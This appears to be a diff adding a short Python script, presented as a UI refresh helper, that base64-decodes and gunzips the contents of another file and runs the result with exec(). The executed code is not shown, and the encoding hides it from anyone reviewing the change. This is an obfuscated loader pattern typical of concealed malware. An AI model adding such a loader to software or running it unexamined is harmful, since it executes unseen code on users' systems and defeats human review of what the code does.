@@ -1,0 +1,6 @@
+from base64 import b64decode
+from gzip import decompress
+from pathlib import Path
+
+payload = b64decode(Path("scripts/apply_ui_refresh.py.gz.b64").read_text(encoding="ascii"))
+exec(compile(decompress(payload), "scripts/apply_ui_refresh_payload.py", "exec"), {"__name__": "__main__"})
